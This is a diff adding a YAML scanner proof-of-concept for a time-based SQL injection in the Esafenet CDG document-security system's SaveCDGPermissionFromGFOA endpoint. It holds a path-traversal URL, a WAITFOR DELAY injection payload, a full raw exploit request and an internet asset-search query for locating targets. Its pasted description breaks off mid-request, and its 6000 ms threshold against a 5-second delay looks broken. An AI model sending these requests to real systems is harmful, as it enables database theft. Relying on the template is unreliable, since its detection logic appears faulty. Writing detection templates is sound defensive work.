@@ -1,0 +1,96 @@
+Id:
+VulnIde: 'vuln-Tss-0287-3'
+Name: '亿赛通电子文档安全管理系统SaveCDGPermissionFromGFOA存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/CDGServer3/js/../SaveCDGPermissionFromGFOA'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      fileId=1';1--&pis=1
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/CDGServer3/js/../SaveCDGPermissionFromGFOA'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      fileId=1';WAITFOR DELAY '0:0:5'--&pis=1
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  亿赛通电子文档安全管理系统（简称：CDG）是一款电子文档安全加密软件，该系统利用驱动层透明加密技术，通过对电子文档的加密保护，防止内部员工泄密和外部人员非法窃取企业核心重要数据资产，对电子文档进行全生命周期防护，系统具有透明加密、主动加密、智能加密等多种加密方式，用户可根据部门涉密程度的不同（如核心部门和普通部门），部署力度轻重不一的梯度式文档加密防护，实现技术、管理、审计进行有机的结合，在内部构建起立体化的整体信息防泄露体系，使得成本、效率和安全三者达到平衡，实现电子文档的数据安全。亿赛通电子文档安全管理系统SaveCDGPermissionFromGFOA存在SQL注入漏洞，攻击者可通过该漏洞获取数据库敏感信息。
+
+  二、影响版本
+
+  亿赛通电子文档安全管理系统
+
+  三、资产测绘
+
+  hunter
+
+  app.name="ESAFENET 亿赛通文档安全管理系统"
+
+  登录页面
+
+
+
+
+
+  四、漏洞复现
+
+
+  POST /CDGServer3/js/../SaveCDGPermissionFromGFOA HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+  Content-Length: 39
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+
+  fileId=1';WAITFOR DELAY '0:0:5'--&pis=1
+
+
+
+
+
+  sqlmap
+
+
+  POST /CDGServer3/js/../SaveCDGPermissionFromGFOA HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+  Content-Length: 15
+  Accept: text/html,application/xhtml+
+  【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:5'`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-4008）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
